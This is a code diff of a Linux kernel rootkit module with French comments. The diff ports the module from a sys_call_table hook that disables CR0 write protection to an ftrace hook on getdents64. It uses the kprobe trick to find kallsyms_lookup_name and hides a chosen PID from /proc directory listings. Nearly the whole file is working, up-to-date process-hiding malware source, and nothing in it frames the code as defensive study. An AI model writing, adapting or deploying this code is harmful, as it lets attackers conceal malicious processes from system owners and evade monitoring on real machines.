@@ -1,160 +1,153 @@
 #include <linux/module.h>
 #include <linux/kernel.h>
 #include <linux/init.h>
-#include <linux/syscalls.h>
 #include <linux/dirent.h>
 #include <linux/uaccess.h>
-#include <linux/kallsyms.h>
-#include <asm/paravirt.h>
 #include <linux/kprobes.h>
+#include <linux/ftrace.h>
 #include <linux/slab.h>
-#include <linux/string.h>   
+#include <linux/string.h>
 
-typedef asmlinkage long(*original_getdents64_t) (
-    unsigned int fd,
-    struct linux_dirent64 __user *dirent,
-    unsigned int count
-);
+/*
+ * Niveau 2 : interception de getdents64 par ftrace.
+ *
+ * Le hook classique de sys_call_table ne fonctionne plus sur les noyaux >= 6.9 :
+ * le dispatch des appels systeme x86-64 passe desormais par un switch genere a la
+ * compilation (x64_sys_call), plus par l'indexation de sys_call_table. On remplace
+ * donc la fonction __x64_sys_getdents64 elle-meme via ftrace (reecriture de RIP),
+ * ce qui reste fonctionnel sur les noyaux recents.
+ */
 
-static original_getdents64_t original_getdents64;
-static unsigned long *sys_call_table;
-static char *hidden_pid = "12345"; 
+static char *hidden_pid = "12345";
+module_param(hidden_pid, charp, 0644);
+MODULE_PARM_DESC(hidden_pid, "PID (nom d'entree /proc) a masquer des listings de repertoire");
 
+/* Signature des wrappers de syscall modernes : un seul argument pt_regs. */
+typedef asmlinkage long (*syscall_wrapper_t)(const struct pt_regs *);
 
-static asmlinkage long hooked_getdents64(
-    unsigned int fd,
-    struct linux_dirent64 __user *dirent,
-    unsigned int count
-) {
-    long ret = original_getdents64(fd, dirent, count);
-    if (ret <= 0) {
-        return ret;
-    }
+static syscall_wrapper_t real_getdents64;
+static unsigned long getdents64_addr;
 
-    printk(KERN_INFO "hooked_getdents64 called for fd: %u, count: %u\n", fd, count);
+/* Resout l'adresse d'un symbole non exporte via l'astuce kprobe (kernels >= 5.7). */
+static unsigned long lookup_name(const char *name)
+{
+	struct kprobe kp = { .symbol_name = "kallsyms_lookup_name" };
+	unsigned long (*kallsyms_lookup_name_func)(const char *);
+	unsigned long addr;
 
-    
+	if (register_kprobe(&kp) < 0)
+		return 0;
+	kallsyms_lookup_name_func = (void *)kp.addr;
+	unregister_kprobe(&kp);
 
-    
-    char *kernel_buffer = kmalloc(ret, GFP_KERNEL);
-    if (!kernel_buffer) {
-        return ret;
-    }
-
-    if (copy_from_user(kernel_buffer, dirent, ret)) {
-        kfree(kernel_buffer);
-        return ret;
-    }
-
-    unsigned long offset = 0;
-    while (offset < ret) {
-        struct linux_dirent64 *d = (struct linux_dirent64 *)(kernel_buffer + offset);
-        char d_name[256];
-        strncpy(d_name, d->d_name, sizeof(d_name));
-        d_name[sizeof(d_name) - 1] = '\0';
-
-        if (strcmp(d_name, hidden_pid) == 0) {
-            unsigned long reclen = d->d_reclen;
-            unsigned long bytes_to_move = ret - (offset + reclen);
-            memmove((char *)d, (char *)d + reclen, bytes_to_move);
-            ret -= reclen;
-            continue;
-        }
-        offset += d->d_reclen;
-    }
-
-    if (copy_to_user(dirent, kernel_buffer, ret)) {
-        kfree(kernel_buffer);
-        return ret;
-    }
-
-    kfree(kernel_buffer);
-    
-    return ret;
+	addr = kallsyms_lookup_name_func(name);
+	return addr;
 }
 
+/*
+ * Notre remplacement de getdents64. On appelle le vrai syscall, puis on retire du
+ * buffer renvoye en espace utilisateur l'entree dont le nom vaut hidden_pid.
+ */
+static asmlinkage long fh_getdents64(const struct pt_regs *regs)
+{
+	/* ABI x86-64 : rdi=fd, rsi=dirent (buffer user), rdx=count. */
+	struct linux_dirent64 __user *dirent =
+		(struct linux_dirent64 __user *)regs->si;
 
+	long ret = real_getdents64(regs);
+	char *kbuf;
+	unsigned long offset = 0;
 
-static void turnoff_writeprotect(void) {
-    unsigned long cr0 = read_cr0();
-    clear_bit(16, &cr0);
-    asm volatile("mov %0, %%cr0" : : "r"(cr0) : "memory"); 
+	if (ret <= 0 || !hidden_pid)
+		return ret;
+
+	kbuf = kmalloc(ret, GFP_KERNEL);
+	if (!kbuf)
+		return ret;
+
+	if (copy_from_user(kbuf, dirent, ret)) {
+		kfree(kbuf);
+		return ret;
+	}
+
+	while (offset < ret) {
+		struct linux_dirent64 *d = (struct linux_dirent64 *)(kbuf + offset);
+
+		if (strcmp(d->d_name, hidden_pid) == 0) {
+			unsigned long reclen = d->d_reclen;
+			unsigned long bytes_to_move = ret - (offset + reclen);
+
+			memmove(d, (char *)d + reclen, bytes_to_move);
+			ret -= reclen;
+			continue; /* ne pas avancer : re-examiner a ce meme offset */
+		}
+		offset += d->d_reclen;
+	}
+
+	if (copy_to_user(dirent, kbuf, ret)) {
+		kfree(kbuf);
+		return ret;
+	}
+
+	kfree(kbuf);
+	return ret;
 }
 
+/*
+ * Callback ftrace : a chaque entree dans __x64_sys_getdents64, on detourne RIP vers
+ * notre fonction. Le test within_module evite la recursion infinie quand fh_getdents64
+ * appelle lui-meme le vrai syscall (l'appelant est alors notre module).
+ */
+static void notrace fh_thunk(unsigned long ip, unsigned long parent_ip,
+			     struct ftrace_ops *ops, struct ftrace_regs *fregs)
+{
+	struct pt_regs *regs = ftrace_get_regs(fregs);
 
-static void turnon_writeprotect(void) {
-    unsigned long cr0 = read_cr0();
-    set_bit(16, &cr0);
-    asm volatile("mov %0, %%cr0" : : "r"(cr0) : "memory");
+	if (!within_module(parent_ip, THIS_MODULE))
+		regs->ip = (unsigned long)fh_getdents64;
 }
 
-static unsigned long *find_sys_call_table(void) {
-    struct kprobe kp = {
-        .symbol_name = "kallsyms_lookup_name"
-    };
-    typedef unsigned long (*kallsyms_lookup_name_t)(const char *name);
-    kallsyms_lookup_name_t kallsyms_lookup_name_func;
-    unsigned long *sctable;
+static struct ftrace_ops fh_ops = {
+	.func = fh_thunk,
+	.flags = FTRACE_OPS_FL_SAVE_REGS |
+		 FTRACE_OPS_FL_RECURSION |
+		 FTRACE_OPS_FL_IPMODIFY,
+};
 
-    
+static int __init rootkit_init(void)
+{
+	int err;
 
-    if (register_kprobe(&kp) < 0) {
-        printk(KERN_ERR "kprobe registration failed\n");
-        return NULL;
-    }
+	getdents64_addr = lookup_name("__x64_sys_getdents64");
+	if (!getdents64_addr) {
+		printk(KERN_ERR "level2: __x64_sys_getdents64 introuvable\n");
+		return -ENOENT;
+	}
+	real_getdents64 = (syscall_wrapper_t)getdents64_addr;
 
-    kallsyms_lookup_name_func = (kallsyms_lookup_name_t)kp.addr;
-    unregister_kprobe(&kp);
+	err = ftrace_set_filter_ip(&fh_ops, getdents64_addr, 0, 0);
+	if (err) {
+		printk(KERN_ERR "level2: ftrace_set_filter_ip = %d\n", err);
+		return err;
+	}
 
-    sctable = (unsigned long *)kallsyms_lookup_name_func("sys_call_table");
+	err = register_ftrace_function(&fh_ops);
+	if (err) {
+		printk(KERN_ERR "level2: register_ftrace_function = %d\n", err);
+		ftrace_set_filter_ip(&fh_ops, getdents64_addr, 1, 0);
+		return err;
+	}
 
-    if (!sctable){
-        printk(KERN_INFO "Couldn't find sys_call_table\n");
-        return NULL;
-    }
-
-    return sctable; 
+	printk(KERN_INFO "level2: hook getdents64 installe (pid cache='%s')\n", hidden_pid);
+	return 0;
 }
 
-
-static int __init rootkit_init(void) {
-    
-
-    unsigned long *sctable = find_sys_call_table();
-    if (!sctable) {
-        printk(KERN_INFO "Failed to find sys_call_table\n");
-        return -1;
-    }
-
-    sys_call_table = sctable;
-    printk(KERN_INFO "sys_call_table found at: %px\n", sys_call_table);
-
-    original_getdents64 = (original_getdents64_t)sys_call_table[__NR_getdents64];
-
-    turnoff_writeprotect();
-    sys_call_table[__NR_getdents64] = (unsigned long)hooked_getdents64;
-    turnon_writeprotect();  
-
-
-    return 0;
+static void __exit rootkit_exit(void)
+{
+	unregister_ftrace_function(&fh_ops);
+	ftrace_set_filter_ip(&fh_ops, getdents64_addr, 1, 0);
+	printk(KERN_INFO "level2: hook getdents64 retire\n");
 }
-
-
-static void __exit rootkit_exit(void) {
-    
-    if (!sys_call_table)
-        return;
-
-    turnoff_writeprotect();
-    sys_call_table[__NR_getdents64] = (unsigned long)original_getdents64;
-    turnon_writeprotect();
-
-    printk(KERN_INFO "Rootkit module unloaded\n");
-
-}
-
-
-
 
 module_init(rootkit_init);
 module_exit(rootkit_exit);
